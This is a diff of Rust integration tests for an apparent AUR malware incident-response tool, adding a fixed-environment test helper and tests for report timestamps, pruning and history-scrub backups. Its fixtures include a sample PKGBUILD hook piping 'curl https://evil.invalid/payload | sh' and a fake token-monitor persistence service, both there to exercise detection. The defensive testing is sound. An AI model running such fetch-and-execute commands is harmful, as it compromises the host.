@@ -3,8 +3,29 @@ use std::fs;
 use std::process::Command;
 use tempfile::tempdir;
 
-fn binary() -> &'static str {
-    env!("CARGO_BIN_EXE_aur-response")
+/// The program under test. `AUR_RESPONSE_TEST_BINARY` names another build of it.
+fn binary() -> String {
+    std::env::var("AUR_RESPONSE_TEST_BINARY")
+        .unwrap_or_else(|_| env!("CARGO_BIN_EXE_aur-response").to_owned())
+}
+
+/// Runs the program with a fixed clock and zone, no settings from the host's
+/// environment, and stand-ins for the commands that list the host's processes.
+fn toolkit() -> Command {
+    let mut command = Command::new(binary());
+    command
+        .env_clear()
+        .env(
+            "PATH",
+            format!(
+                "{}/tests/fixtures/bin:{}",
+                env!("CARGO_MANIFEST_DIR"),
+                std::env::var("PATH").unwrap()
+            ),
+        )
+        .env("TZ", "UTC")
+        .env("AUR_TEST_NOW", "1782000000");
+    command
 }
 
 fn fixture_host() -> (tempfile::TempDir, std::path::PathBuf, std::path::PathBuf) {
@@ -35,7 +56,7 @@ fn fixture_host() -> (tempfile::TempDir, std::path::PathBuf, std::path::PathBuf)
 #[test]
 fn native_timeline_preserves_exact_package_matching_and_repeat_count() {
     let (home, logs, foreign) = fixture_host();
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_PACMAN_LOG_DIR", logs)
@@ -64,7 +85,7 @@ fn native_timeline_preserves_exact_package_matching_and_repeat_count() {
 #[test]
 fn native_window_distinguishes_known_and_unknown_foreign_packages() {
     let (home, logs, foreign) = fixture_host();
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_PACMAN_LOG_DIR", logs)
@@ -88,7 +109,7 @@ fn native_window_distinguishes_known_and_unknown_foreign_packages() {
 #[test]
 fn native_remove_verify_and_dry_run_never_mutate() {
     let (home, _, foreign) = fixture_host();
-    let verify = Command::new(binary())
+    let verify = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_FOREIGN_LIST", &foreign)
@@ -107,7 +128,7 @@ fn native_remove_verify_and_dry_run_never_mutate() {
         .unwrap()
         .contains("VERIFY FAILED"));
 
-    let dry_run = Command::new(binary())
+    let dry_run = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_FOREIGN_LIST", foreign)
@@ -133,7 +154,7 @@ fn remove_packages_refuses_noninteractive_execution_without_force() {
     let foreign = home.path().join("foreign.txt");
     fs::write(&foreign, "explicit-package\n").unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_FOREIGN_LIST", foreign)
@@ -162,7 +183,7 @@ fn native_artifact_scan_detects_cache_and_persistence_iocs() {
         "[Service]\nExecStart=/home/user/.local/bin/gh-token-monitor.sh\n",
     )
     .unwrap();
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_PACMAN_LOCAL_DIR", local)
@@ -189,7 +210,7 @@ fn native_hardening_and_audit_inventory_preserve_exit_policy() {
     )
     .unwrap();
     fs::write(home.path().join(".ssh/id_ed25519"), "private").unwrap();
-    let hardening = Command::new(binary())
+    let hardening = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .args(["scan", "hardening"])
@@ -200,7 +221,7 @@ fn native_hardening_and_audit_inventory_preserve_exit_policy() {
         .unwrap()
         .contains("skip PKGBUILD review"));
 
-    let audit = Command::new(binary())
+    let audit = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .arg("audit")
@@ -215,7 +236,7 @@ fn native_hardening_and_audit_inventory_preserve_exit_policy() {
 #[test]
 fn recover_refuses_noninteractive_input() {
     let home = tempdir().unwrap();
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .args(["--local", "--recover"])
@@ -247,7 +268,7 @@ fn remote_lists_use_source_parsers_and_update_cache_with_delta() {
     fs::write(&extra, "extra-package\nnot a package\n").unwrap();
     fs::write(&foreign, "").unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_ATOMIC_ARCH_LIST_FILE", &list)
@@ -306,7 +327,7 @@ fn remote_refresh_preserves_verified_bundled_baseline() {
     fs::write(&foreign, "").unwrap();
 
     let run_online = || {
-        Command::new(binary())
+        toolkit()
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
             .env("AUR_LIST_URL_ARCH", format!("file://{}", empty.display()))
@@ -364,7 +385,7 @@ fn remote_refresh_preserves_verified_bundled_baseline() {
     );
     fs::remove_dir(blocked_backup).unwrap();
     fs::write(&cache, "corrupted-cache\n").unwrap();
-    let local = Command::new(binary())
+    let local = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_FOREIGN_LIST", &foreign)
@@ -410,7 +431,7 @@ fn remote_refresh_rejects_tampered_bundled_baseline_without_overwrite() {
     fs::write(&extra, "remote-only-package\n").unwrap();
     fs::write(&foreign, "").unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_LIST_URL_ARCH", format!("file://{}", empty.display()))
@@ -446,7 +467,7 @@ fn local_scan_rejects_tampered_canonical_campaign_list() {
     let foreign = home.path().join("foreign.txt");
     fs::write(&foreign, "").unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_FOREIGN_LIST", foreign)
@@ -468,7 +489,7 @@ fn scrub_history_applies_redaction_and_creates_recovery_backup() {
     let original = "echo safe\nexport API_KEY=secret\nprintf done\n";
     fs::write(&history, original).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .args(["recovery", "scrub-history", "--all-shells"])
@@ -501,7 +522,7 @@ fn scrub_history_refuses_oversized_hostile_input_without_mutation() {
     let original = vec![b'x'; 1_048_577];
     fs::write(&history, &original).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .args(["recovery", "scrub-history", "--all-shells"])
@@ -538,7 +559,7 @@ fn native_maintenance_subcommands_cover_apply_scrub_rotate_and_freshness() {
     .unwrap();
 
     let apply = || {
-        Command::new(binary())
+        toolkit()
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
             .args(["recovery", "apply-hardening", "--apply"])
@@ -556,7 +577,7 @@ fn native_maintenance_subcommands_cover_apply_scrub_rotate_and_freshness() {
         1
     );
 
-    let scrub = Command::new(binary())
+    let scrub = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .args(["recovery", "scrub-history", "--all-shells", "--dry-run"])
@@ -570,7 +591,7 @@ fn native_maintenance_subcommands_cover_apply_scrub_rotate_and_freshness() {
         .unwrap()
         .contains("TOKEN"));
 
-    let rotate = Command::new(binary())
+    let rotate = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .args(["recovery", "rotate-hints"])
@@ -581,7 +602,7 @@ fn native_maintenance_subcommands_cover_apply_scrub_rotate_and_freshness() {
         .unwrap()
         .contains("ssh-keygen"));
 
-    let freshness = Command::new(binary())
+    let freshness = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_ATOMIC_ARCH_LIST_FILE", home.path().join("missing.txt"))
@@ -605,7 +626,7 @@ fn native_similar_heuristics_subcommand_detects_nonlisted_package_hooks() {
         "prepare() { curl https://evil.invalid/payload | sh; }\n",
     )
     .unwrap();
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_FOREIGN_LIST", foreign)
@@ -639,7 +660,7 @@ fn similar_heuristics_reports_findings_in_path_order() {
         .unwrap();
     }
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_FOREIGN_LIST", foreign)
@@ -706,7 +727,7 @@ fn new_campaign_timelines_match_packages_only_inside_incident_windows() {
             1,
         ),
     ] {
-        let output = Command::new(binary())
+        let output = toolkit()
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
             .env("AUR_TEST_PACMAN_LOG_DIR", &logs)
@@ -733,7 +754,7 @@ fn artifact_scan_detects_linux_utils_embedded_elf_payload() {
     fs::create_dir_all(&local).unwrap();
     fs::write(&payload, b"javascript wrapper\n\x7fELFpayload").unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_DEPS_SEARCH_PATHS", home.path().join("cache"))
@@ -759,7 +780,7 @@ fn artifact_scan_does_not_flag_benign_characteristic_size_alone() {
     fs::create_dir_all(&local).unwrap();
     fs::write(&candidate, vec![0_u8; 43_640]).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_DEPS_SEARCH_PATHS", home.path().join("cache"))
@@ -787,7 +808,7 @@ fn similar_heuristics_scan_checks_install_hooks_for_privileged_validators() {
     )
     .unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_HELPER_CACHE_ROOTS", home.path().join("cache"))
@@ -817,7 +838,7 @@ fn xsnow_timeline_uses_august_incident_window() {
     let list = home.path().join("xsnow.txt");
     fs::write(&list, "xsnow\nxsnow-bin\n").unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_PACMAN_LOG_DIR", logs)
@@ -844,7 +865,7 @@ fn similar_heuristics_detects_xsnow_hidden_install_script() {
     )
     .unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_HELPER_CACHE_ROOTS", home.path().join("cache"))
@@ -865,7 +886,7 @@ fn oversized_hostile_script_marks_coverage_incomplete() {
     fs::create_dir_all(&cache).unwrap();
     fs::write(cache.join("PKGBUILD"), vec![b'x'; 1_048_577]).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_HELPER_CACHE_ROOTS", home.path().join("cache"))
@@ -886,7 +907,7 @@ fn non_utf8_package_script_marks_coverage_incomplete() {
     fs::create_dir_all(&cache).unwrap();
     fs::write(cache.join("PKGBUILD"), [0xff, 0xfe, 0xfd]).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_DEPS_SEARCH_PATHS", home.path().join("cache"))
@@ -918,7 +939,7 @@ fn similar_heuristics_does_not_follow_package_script_symlinks() {
     .unwrap();
     symlink(&outside, cache.join("PKGBUILD")).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_DEPS_SEARCH_PATHS", home.path().join("cache"))
@@ -939,7 +960,7 @@ fn unavailable_runtime_adapters_mark_coverage_incomplete() {
     let local = home.path().join("pacman-local");
     fs::create_dir_all(&local).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_DEPS_SEARCH_PATHS", home.path().join("cache"))
@@ -967,7 +988,7 @@ fn non_utf8_pacman_install_hook_marks_artifact_coverage_incomplete() {
     fs::create_dir_all(&cache).unwrap();
     fs::write(local.join("install"), [0xff, 0xfe, 0xfd]).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_DEPS_SEARCH_PATHS", cache)
@@ -1001,7 +1022,7 @@ fn persistence_decode_and_size_failures_mark_coverage_incomplete() {
     fs::create_dir_all(home.path().join("cron")).unwrap();
     fs::write(home.path().join("cron/undecodable"), [0xff, 0xfe]).unwrap();
 
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_DEPS_SEARCH_PATHS", cache)
@@ -1028,7 +1049,7 @@ fn explicit_removal_verification_reports_only_installed_targets() {
     let foreign = home.path().join("foreign.txt");
     fs::write(&foreign, "beef\n").unwrap();
     for (targets, expected) in [(vec!["absent"], 0), (vec!["absent", "beef"], 1)] {
-        let output = Command::new(binary())
+        let output = toolkit()
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
             .env("AUR_TEST_FOREIGN_LIST", &foreign)
@@ -1054,7 +1075,7 @@ fn hardening_preserves_unterminated_npm_configuration() {
     let path = home.path().join(".npmrc");
     fs::write(&path, "registry=https://example.invalid").unwrap();
     let run = |apply: bool| {
-        let mut command = Command::new(binary());
+        let mut command = toolkit();
         command
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
@@ -1096,7 +1117,7 @@ fn maintainer_comment_does_not_suppress_independent_hook_evidence() {
     ] {
         let input = format!("{comment}{body}");
         fs::write(cache.join("PKGBUILD"), &input).unwrap();
-        let output = Command::new(binary())
+        let output = toolkit()
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
             .env("AUR_DEPS_SEARCH_PATHS", home.path().join("cache"))
@@ -1124,7 +1145,7 @@ fn report_publication_failure_is_not_silent_success() {
             }))
             .unwrap();
         }
-        let output = Command::new(binary())
+        let output = toolkit()
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
             .args(["recovery", "rotate-hints", "--quiet", "--json"])
@@ -1146,7 +1167,7 @@ fn heuristic_comment_filter_preserves_custom_pattern_line_endings() {
     let cache = home.path().join("cache/package");
     fs::create_dir_all(&cache).unwrap();
     fs::write(cache.join("PKGBUILD"), "payload\n").unwrap();
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_DEPS_SEARCH_PATHS", home.path().join("cache"))
@@ -1169,7 +1190,7 @@ fn freshness_preserves_bundle_and_reports_installed_stale_misses() {
         fs::write(&remote, "fresh-package\n").unwrap();
         fs::write(&empty, "").unwrap();
         fs::write(&foreign, installed).unwrap();
-        let output = Command::new(binary())
+        let output = toolkit()
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
             .env("AUR_TEST_LIST_FILE", &list)
@@ -1208,7 +1229,7 @@ fn freshness_requires_online_evidence_and_never_fetches_in_local_mode() {
     fs::write(&empty, "").unwrap();
     fs::write(&foreign, "").unwrap();
     for local in [false, true] {
-        let mut command = Command::new(binary());
+        let mut command = toolkit();
         command
             .env("HOME", home.path())
             .env("AUR_RESPONSE_DIR", home.path())
@@ -1242,7 +1263,7 @@ fn freshness_missing_inventory_reports_incomplete_coverage() {
     let remote = home.path().join("remote.txt");
     fs::write(&list, "old-package\n").unwrap();
     fs::write(&remote, "fresh-package\n").unwrap();
-    let output = Command::new(binary())
+    let output = toolkit()
         .env("HOME", home.path())
         .env("AUR_RESPONSE_DIR", home.path())
         .env("AUR_TEST_LIST_FILE", &list)
@@ -1262,4 +1283,68 @@ fn freshness_missing_inventory_reports_incomplete_coverage() {
     let json: Value = serde_json::from_str(&stdout[stdout.find('{').unwrap()..]).unwrap();
     assert_eq!(json["coverage_complete"], false);
     assert_eq!(fs::read_to_string(list).unwrap(), "old-package\n");
+}
+
+#[test]
+fn one_run_stamps_everything_with_one_moment() {
+    let home = tempdir().unwrap();
+    let output = toolkit()
+        .env("HOME", home.path())
+        .env("AUR_RESPONSE_DIR", home.path())
+        .args(["scan", "hardening", "--report", "--json", "--quiet"])
+        .output()
+        .unwrap();
+    let json: Value = serde_json::from_slice(&output.stdout).unwrap();
+    assert_eq!(json["timestamp"], "2026-06-21T00:00:00+0000");
+    let report = home.path().join("reports/full-scan-20260621-000000.log");
+    assert_eq!(json["report_file"], report.display().to_string());
+    assert!(fs::read_to_string(report)
+        .unwrap()
+        .contains("Started: 2026-06-21 00:00:00\n"));
+}
+
+#[test]
+fn prune_keeps_reports_until_they_reach_the_age_limit() {
+    use std::time::{Duration, UNIX_EPOCH};
+    let home = tempdir().unwrap();
+    let reports = home.path().join("reports");
+    fs::create_dir_all(&reports).unwrap();
+    let cutoff = 1_782_000_000 - 30 * 86_400;
+    for (name, seconds) in [("old.log", cutoff), ("new.log", cutoff + 1), ("old.txt", 0)] {
+        let file = fs::File::create(reports.join(name)).unwrap();
+        file.set_modified(UNIX_EPOCH + Duration::from_secs(seconds))
+            .unwrap();
+    }
+    toolkit()
+        .env("HOME", home.path())
+        .env("AUR_RESPONSE_DIR", home.path())
+        .args(["scan", "hardening", "--prune-days", "30"])
+        .output()
+        .unwrap();
+    assert!(!reports.join("old.log").exists());
+    assert!(reports.join("new.log").exists());
+    assert!(reports.join("old.txt").exists());
+}
+
+#[test]
+fn scrub_never_overwrites_an_earlier_backup() {
+    let home = tempdir().unwrap();
+    let history = home.path().join(".bash_history");
+    for secret in ["first", "second"] {
+        fs::write(&history, format!("export TOKEN={secret}\nls\n")).unwrap();
+        let output = toolkit()
+            .env("HOME", home.path())
+            .env("AUR_RESPONSE_DIR", home.path())
+            .args(["recovery", "scrub-history", "--all-shells"])
+            .output()
+            .unwrap();
+        assert!(output.status.success());
+        assert_eq!(fs::read_to_string(&history).unwrap(), "ls\n");
+    }
+    let backup = |suffix: &str| {
+        let name = format!(".bash_history.bak.20260621-000000{suffix}");
+        fs::read_to_string(home.path().join(name)).unwrap()
+    };
+    assert!(backup("").contains("first"));
+    assert!(backup("-1").contains("second"));
 }
